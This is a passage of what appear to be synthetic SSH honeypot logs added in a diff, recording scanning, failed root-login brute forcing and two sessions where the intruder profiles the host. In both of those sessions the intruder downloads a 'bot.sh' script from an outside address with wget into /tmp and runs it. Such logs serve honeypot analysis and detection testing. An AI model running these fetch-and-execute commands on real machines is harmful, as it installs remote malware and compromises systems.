+{"eventid": "cowrie.command.input", "session": "sess_expl_008", "src_ip": "179.43.169.102", "input": "uname -a", "timestamp": "2026-11-29T10:19:32.500000Z"}
+{"eventid": "cowrie.command.input", "session": "sess_expl_008", "src_ip": "179.43.169.102", "input": "cat /proc/cpuinfo", "timestamp": "2026-11-29T10:19:34.700000Z"}
+{"eventid": "cowrie.command.input", "session": "sess_expl_008", "src_ip": "179.43.169.102", "input": "wget http://198.51.100.42/bot.sh -O /tmp/b.sh", "timestamp": "2026-11-29T10:19:36.900000Z"}
+{"eventid": "cowrie.command.input", "session": "sess_expl_008", "src_ip": "179.43.169.102", "input": "chmod +x /tmp/b.sh && /tmp/b.sh", "timestamp": "2026-11-29T10:19:39.100000Z"}
+{"eventid": "cowrie.session.closed", "session": "sess_expl_008", "src_ip": "179.43.169.102", "duration": 31.9818, "timestamp": "2026-11-29T10:20:01.981800Z"}
+{"eventid": "cowrie.session.connect", "session": "sess_scan_009", "src_ip": "103.145.12.91", "src_port": 40027, "dst_port": 2222, "timestamp": "2026-11-29T10:20:15Z"}
+{"eventid": "cowrie.client.version", "session": "sess_scan_009", "src_ip": "103.145.12.91", "version": "SSH-2.0-Go", "timestamp": "2026-11-29T10:20:15.080000Z"}
+{"eventid": "cowrie.session.closed", "session": "sess_scan_009", "src_ip": "103.145.12.91", "duration": 0.1159, "timestamp": "2026-11-29T10:20:15.115900Z"}
+{"eventid": "cowrie.session.connect", "session": "sess_brute_009", "src_ip": "45.148.10.77", "src_port": 41028, "dst_port": 2222, "timestamp": "2026-11-29T10:21:00Z"}
+{"eventid": "cowrie.client.version", "session": "sess_brute_009", "src_ip": "45.148.10.77", "version": "SSH-2.0-PuTTY_Release_0.78", "timestamp": "2026-11-29T10:21:00.120000Z"}
+{"eventid": "cowrie.login.failed", "session": "sess_brute_009", "src_ip": "45.148.10.77", "username": "root", "password": "REDACTED", "timestamp": "2026-11-29T10:21:00.300000Z"}
+{"eventid": "cowrie.login.failed", "session": "sess_brute_009", "src_ip": "45.148.10.77", "username": "root", "password": "REDACTED", "timestamp": "2026-11-29T10:21:00.550000Z"}
+{"eventid": "cowrie.login.failed", "session": "sess_brute_009", "src_ip": "45.148.10.77", "username": "root", "password": "REDACTED", "timestamp": "2026-11-29T10:21:00.800000Z"}
+{"eventid": "cowrie.login.failed", "session": "sess_brute_009", "src_ip": "45.148.10.77", "username": "root", "password": "REDACTED", "timestamp": "2026-11-29T10:21:01.050000Z"}
+{"eventid": "cowrie.login.failed", "session": "sess_brute_009", "src_ip": "45.148.10.77", "username": "ubuntu", "password": "REDACTED", "timestamp": "2026-11-29T10:21:01.300000Z"}
+{"eventid": "cowrie.login.failed", "session": "sess_brute_009", "src_ip": "45.148.10.77", "username": "admin", "password": "REDACTED", "timestamp": "2026-11-29T10:21:01.550000Z"}
+{"eventid": "cowrie.session.closed", "session": "sess_brute_009", "src_ip": "45.148.10.77", "duration": 5.3417, "timestamp": "2026-11-29T10:21:05.341700Z"}
+{"eventid": "cowrie.session.connect", "session": "sess_expl_009", "src_ip": "5.188.206.18", "src_port": 42029, "dst_port": 2222, "timestamp": "2026-11-29T10:21:45Z"}
+{"eventid": "cowrie.client.version", "session": "sess_expl_009", "src_ip": "5.188.206.18", "version": "SSH-2.0-OpenSSH_8.4p1", "timestamp": "2026-11-29T10:21:45.100000Z"}
+{"eventid": "cowrie.login.success", "session": "sess_expl_009", "src_ip": "5.188.206.18", "username": "root", "password": "REDACTED", "timestamp": "2026-11-29T10:21:46.100000Z"}
+{"eventid": "cowrie.command.input", "session": "sess_expl_009", "src_ip": "5.188.206.18", "input": "uname -a", "timestamp": "2026-11-29T10:21:47.500000Z"}
+{"eventid": "cowrie.command.input", "session": "sess_expl_009", "src_ip": "5.188.206.18", "input": "cat /proc/cpuinfo", "timestamp": "2026-11-29T10:21:49.700000Z"}
+{"eventid": "cowrie.command.input", "session": "sess_expl_009", "src_ip": "5.188.206.18", "input": "wget http://198.51.100.42/bot.sh -O /tmp/b.sh", "timestamp": "2026-11-29T10:21:51.900000Z"}
+{"eventid": "cowrie.command.input", "session": "sess_expl_009", "src_ip": "5.188.206.18", "input": "chmod +x /tmp/b.sh && /tmp/b.sh", "timestamp": "2026-11-29T10:21:54.100000Z"}
+{"eventid": "cowrie.session.closed", "session": "sess_expl_009", "src_ip": "5.188.206.18", "duration": 45.2192, "timestamp": "2026-11-29T10:22:30.219200Z"}
